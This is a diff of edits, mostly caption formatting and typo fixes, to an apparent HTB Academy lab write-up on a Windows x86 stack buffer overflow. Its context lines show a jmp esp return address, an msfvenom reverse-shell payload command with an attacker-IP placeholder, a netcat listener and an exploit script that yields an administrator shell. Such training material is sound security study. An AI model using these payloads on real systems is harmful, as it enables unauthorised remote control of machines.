+*Figure 35.3 — Lab execution and output verification (Page 35)*
 
 
 →
@@ -1012,16 +1012,16 @@ student\Desktop\ByteArray_4.bin
 *
 
 ![Figure 36.1 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p036_01.jpg)
-*_Figure 36.1 — Lab execution and output verification (Page 36)_*
+*Figure 36.1 — Lab execution and output verification (Page 36)*
 
 ![Figure 36.2 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p036_02.jpg)
-*_Figure 36.2 — Lab execution and output verification (Page 36)_*
+*Figure 36.2 — Lab execution and output verification (Page 36)*
 
 ![Figure 36.3 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p036_03.jpg)
-*_Figure 36.3 — Lab execution and output verification (Page 36)_*
+*Figure 36.3 — Lab execution and output verification (Page 36)*
 
 ![Figure 36.4 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p036_04.jpg)
-*_Figure 36.4 — Lab execution and output verification (Page 36)_*
+*Figure 36.4 — Lab execution and output verification (Page 36)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1030,18 +1030,20 @@ And we search the command:
 jmp esp
 
 ![Figure 37.1 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p037_01.jpg)
-*_Figure 37.1 — Lab execution and output verification (Page 37)_*
+*Figure 37.1 — Lab execution and output verification (Page 37)*
 
 ![Figure 37.2 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p037_02.jpg)
-*_Figure 37.2 — Lab execution and output verification (Page 37)_*
+*Figure 37.2 — Lab execution and output verification (Page 37)*
 
 
 We take the first one: 0X621014E3.
 
 Lastly, we will generate the msfvenom payload. We will make sure to exclude
 the bad characters:
-msfvenom -p 'windows/shell_reverse_tcp' LHOST=`<attacker-IP>`
-LPORT=4444 -f 'python' -b '\x00\x0A\x0D'
+
+```bash
+msfvenom -p 'windows/shell_reverse_tcp' LHOST=<attacker-IP> LPORT=4444 -f 'python' -b '\x00\x0A\x0D'
+```
 
 
 *
@@ -1049,7 +1051,7 @@ LPORT=4444 -f 'python' -b '\x00\x0A\x0D'
 
 The payload will initiate reverse shell to the listener in 10.10.15.74:4444.
 
-Lets make ready netcat listener on the arbitrary port 4444:
+Let's make ready netcat listener on the arbitrary port 4444:
 ```bash
 nc -lnvp 4444
 ```
@@ -1058,16 +1060,16 @@ nc -lnvp 4444
 And prepare the final exploit script:
 
 ![Figure 38.1 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p038_01.jpg)
-*_Figure 38.1 — Lab execution and output verification (Page 38)_*
+*Figure 38.1 — Lab execution and output verification (Page 38)*
 
 ![Figure 38.2 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p038_02.jpg)
-*_Figure 38.2 — Lab execution and output verification (Page 38)_*
+*Figure 38.2 — Lab execution and output verification (Page 38)*
 
 ![Figure 38.3 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p038_03.jpg)
-*_Figure 38.3 — Lab execution and output verification (Page 38)_*
+*Figure 38.3 — Lab execution and output verification (Page 38)*
 
 ![Figure 38.4 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p038_04.jpg)
-*_Figure 38.4 — Lab execution and output verification (Page 38)_*
+*Figure 38.4 — Lab execution and output verification (Page 38)*
 
 
 import socket
@@ -1093,7 +1095,7 @@ exploit()
 ```
 replace the &lt;msfvenom payload> with the payload generated above (as the
 payload is specific for the listener in '10.10.15.74:4444', it was not included
-explicity).
+explicitly).
 
 The script was saved as 'exploit.py':
 
@@ -1101,7 +1103,7 @@ The script was saved as 'exploit.py':
 *
 
 ![Figure 39.1 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p039_01.png)
-*_Figure 39.1 — Lab execution and output verification (Page 39)_*
+*Figure 39.1 — Lab execution and output verification (Page 39)*
 
 
 *note – the address of the target machine was changed as it took me several
@@ -1110,7 +1112,7 @@ sessions to complete the skill assessments. *
 *Before we run the script – at this point we can shut down the side machine.
 we focus here entirely on the target machine.*
 
-Now lets run the script:
+Now let's run the script:
 ```bash
 python script.py
 ```
@@ -1119,16 +1121,16 @@ the script itself produces no output, but inspecting the listener:
 We have an administrator shell!
 
 ![Figure 40.1 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p040_01.jpg)
-*_Figure 40.1 — Lab execution and output verification (Page 40)_*
+*Figure 40.1 — Lab execution and output verification (Page 40)*
 
 ![Figure 40.2 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p040_02.jpg)
-*_Figure 40.2 — Lab execution and output verification (Page 40)_*
+*Figure 40.2 — Lab execution and output verification (Page 40)*
 
 
 From here the path obtaining the flag is short:
 
 ![Figure 41.1 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-windows-x86/p041_01.jpg)
-*_Figure 41.1 — Lab execution and output verification (Page 41)_*
+*Figure 41.1 — Lab execution and output verification (Page 41)*
 
 
 ---
